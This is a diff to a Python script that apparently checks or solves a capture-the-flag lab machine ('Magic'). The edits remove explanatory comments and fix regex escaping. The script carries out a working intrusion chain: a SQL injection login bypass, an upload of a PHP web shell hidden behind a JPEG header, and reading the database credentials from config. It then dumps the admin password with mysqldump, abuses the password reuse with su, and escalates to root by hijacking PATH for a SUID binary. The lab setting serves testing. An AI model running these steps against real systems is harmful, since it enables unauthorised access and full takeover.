@@ -21,8 +21,6 @@ session = requests.Session()
 response = session.get(BASE + "/", timeout=20)
 require(response.status_code == 200 and "Image archive" in response.text, "Public gallery is unavailable")
 
-# The original login query concatenates both fields. This boolean injection must
-# create the authenticated session without knowing the admin password.
 login = session.post(
     BASE + "/login.php",
     data={"username": "admin' OR '1'='1' -- ", "password": "not-the-password"},
@@ -41,8 +39,6 @@ require(
 )
 print("PASS: unauthenticated SQL injection login bypass")
 
-# Keep a genuine JPEG header so exif_imagetype accepts the upload. The PHP
-# payload follows the image data; .htaccess handles the embedded .php suffix.
 photo = session.get(BASE + "/assets/images/pic01.jpg", timeout=20)
 require(
     photo.status_code == 200 and photo.content.startswith(b"\xff\xd8\xff"),
@@ -75,16 +71,17 @@ def web_command(command):
     return result.content[start + len(BEGIN):end].decode("utf-8", errors="replace")
 
 identity = web_command("id")
-require(re.search(r"uid=\d+\\(www-data\\)", identity), "Uploaded PHP did not execute as www-data")
+require(
+    re.search(r"uid=\d+\(www-data\)", identity) is not None,
+    "Uploaded PHP did not execute as www-data",
+)
 web_flag = web_command("cat /var/www/Magic-private/web.flag")
 require(EXPECTED_WEB in web_flag, "Web Flag could not be read through the uploaded PHP shell")
 print("PASS: real image upload reaches PHP execution as www-data and reads Web Flag")
 
-# Recover the database account from the readable application configuration,
-# then use mysqldump (the interactive mysql client is intentionally absent).
 database_config = web_command("cat /var/www/Magic/db.php5")
-db_user_match = re.search(r"\\$dbUsername\\s*=\\s*'([^']+)'", database_config)
-db_pass_match = re.search(r"\\$dbUserPassword\\s*=\\s*'([^']+)'", database_config)
+db_user_match = re.search(r"\$dbUsername\s*=\s*'([^']+)'", database_config)
+db_pass_match = re.search(r"\$dbUserPassword\s*=\s*'([^']+)'", database_config)
 require(
     db_user_match is not None and db_pass_match is not None,
     "Database credentials were not recoverable from the application config",
@@ -95,13 +92,11 @@ dump_command = (
     f"-u {shlex.quote(db_user)} -p{shlex.quote(db_password)} Magic login 2>&1"
 )
 dump = web_command(dump_command)
-admin_password_match = re.search(r"\\(1,'admin','([^']+)'\\)", dump)
+admin_password_match = re.search(r"\(1,'admin','([^']+)'\)", dump)
 require(admin_password_match is not None, "mysqldump did not expose the seeded admin credential")
 user_password = admin_password_match.group(1)
 print("PASS: application DB credentials and reused system-account password recovered")
 
-# The recovered application password is reused by the local theseus account.
-# A PTY is required because su reads the password from its controlling terminal.
 inner = """set -eu
 echo '[theseus identity]'
 id
@@ -109,14 +104,14 @@ echo '[User Flag]'
 cat /home/theseus/user.txt
 test "$(stat -c '%U:%G:%a' /bin/sysinfo)" = "root:users:4750"
 mkdir -p /tmp/magic-path
-printf '%s\\\\n' '#!/bin/sh' 'id' '/bin/cat /root/root.txt' > /tmp/magic-path/lshw
+printf '%s\\n' '#!/bin/sh' 'id' '/bin/cat /root/root.txt' > /tmp/magic-path/lshw
 chmod 0755 /tmp/magic-path/lshw
 echo '[SUID sysinfo]'
 PATH=/tmp/magic-path:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin /bin/sysinfo
 """
 su_command = "su -s /bin/bash -c " + shlex.quote(inner) + " theseus"
 pty_command = (
-    "printf '%s\\\\n' "
+    "printf '%s\\n' "
     + shlex.quote(user_password)
     + " | script -q -e -c "
     + shlex.quote(su_command)
@@ -124,7 +119,7 @@ pty_command = (
 )
 privilege_output = web_command(pty_command)
 require(
-    re.search(r"uid=\\d+\\(theseus\\)", privilege_output) is not None
+    re.search(r"uid=\d+\(theseus\)", privilege_output) is not None
     and EXPECTED_USER in privilege_output,
     "su did not reach theseus or the User Flag was unreadable",
 )
